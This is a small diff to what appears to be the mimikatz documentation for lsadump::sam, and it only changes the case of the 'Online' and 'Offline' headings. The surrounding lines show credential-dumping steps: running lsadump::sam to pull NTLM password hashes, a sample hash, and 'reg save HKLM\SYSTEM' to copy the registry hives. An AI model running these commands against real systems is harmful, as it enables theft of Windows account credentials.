@@ -4,7 +4,7 @@
 This command dumps the Security Account Managers (`SAM`) database. It contains NTLM, and sometimes LM hash, of users passwords.
 It can work in two modes: online (with `SYSTEM` user or token) or offline (with `SYSTEM` & `SAM` hives or backup)
 
-### Online
+### online
 If you're not `SYSTEM` or using an impersonated `SYSTEM` token, you'll have access denied error:
 ```
 mimikatz # lsadump::sam
@@ -53,7 +53,7 @@ LM   :
 NTLM : cc36cf7a8514893efccd332446158b1a
 ```
 
-### Offline
+### offline
 You can backup `SYSTEM` & `SAM` hives with:
 ```
 reg save HKLM\SYSTEM SystemBkup.hiv
